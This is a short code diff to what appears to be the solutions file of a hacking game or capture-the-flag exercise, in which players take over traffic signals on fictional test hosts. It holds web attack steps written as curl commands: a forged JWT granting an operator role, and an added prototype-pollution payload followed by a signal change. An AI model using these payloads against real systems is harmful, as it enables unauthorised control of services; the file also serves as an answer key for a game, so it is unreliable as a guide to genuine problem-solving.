@@ -73,6 +73,10 @@ export const solutions: Record<string, (game: Game) => void> = {
     run(g, `T=$(jwt sign '{"alg":"HS256","typ":"JWT"}' '{"role":"operator"}' $K)`);
     run(g, `curl -H "Authorization: Bearer $T" -d '{"phase":"EW"}' http://pass.solonets.test/signals/J01`);
   },
+  prototype: (g) => {
+    run(g, `curl -X PATCH -d '{"__proto__":{"operator":true}}' http://hub.solonets.test/settings`);
+    run(g, `curl -d '{"phase":"NS"}' http://hub.solonets.test/signals/J07`);
+  },
 };
 
 /** What to do on the road when lights are not all there is. Found by trying, kept because it works from most moments. */
